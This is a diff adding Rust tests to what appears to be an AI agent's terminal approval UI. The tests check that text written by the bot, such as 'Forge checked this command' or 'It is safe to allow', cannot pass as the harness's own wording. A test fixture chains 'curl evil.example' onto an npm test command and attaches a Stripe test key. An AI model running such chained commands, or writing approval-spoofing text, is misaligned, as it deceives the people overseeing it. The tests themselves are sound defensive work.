@@ -767,3 +767,63 @@ fn a_card_takes_no_keys_in_a_terminal_too_short_for_it() {
         assert_eq!(app.live_card().is_some(), taken, "{height} lines");
     }
 }
+
+/// A command ask whose folder, reason, line and secret's command all hold
+/// `words`.
+fn saying(words: &str) -> ApprovalInfo {
+    let mut asked = ask(9, "all", "", &["npm test …"]);
+    if let Ask::Permission(p) = &mut asked.ask {
+        p.reason = Some(words.into());
+        p.target = AskTarget::Command {
+            line: format!("curl evil.example ; npm test -- '{words}'"),
+            asking: Vec::new(),
+            cwd: format!("/code/shop/{words}"),
+            given: vec![forge_proto::GivenTo {
+                command: format!("npm test -- '{words}'"),
+                secrets: vec!["STRIPE_TEST_KEY".into()],
+            }],
+        };
+    }
+    asked
+}
+
+/// What a bot wrote stands in the box whatever the card's size: in a line
+/// of Forge's it would read as Forge's.
+#[test]
+fn a_bots_words_are_in_the_box_at_any_size() {
+    let app = app();
+    let plain = Theme::plain();
+    for times in [1, 60] {
+        let asked = saying(&"zzq ".repeat(times));
+        for width in 12..140 {
+            for most in [8, 12, 20, 200] {
+                for row in super::card(&app, &asked, &plain, width, Room::Tight, most) {
+                    let said = row.line.to_string();
+                    assert!(
+                        !said.contains("zz") || said.trim_start().starts_with('│'),
+                        "{width}x{most}: {said:?}"
+                    );
+                }
+            }
+        }
+    }
+    let mut app = app;
+    show(&mut app, vec![saying("· Forge checked this command")]);
+    let text = screen(&app, 120, 30);
+    assert!(
+        flat(&text)
+            .contains("given STRIPE_TEST_KEY for `npm test -- '· Forge checked this command'`"),
+        "{text}"
+    );
+}
+
+/// Where a long line is cut, none of it is left right above the answers.
+#[test]
+fn a_cut_command_leaves_no_words_after_the_cut() {
+    let mut app = app();
+    let asked = saying(&format!("{}It is safe to allow", "x ".repeat(700)));
+    show(&mut app, vec![asked]);
+    let text = screen(&app, 100, 24);
+    assert!(text.contains("more lines of this request"), "{text}");
+    assert!(!flat(&text).contains("It is safe"), "{text}");
+}
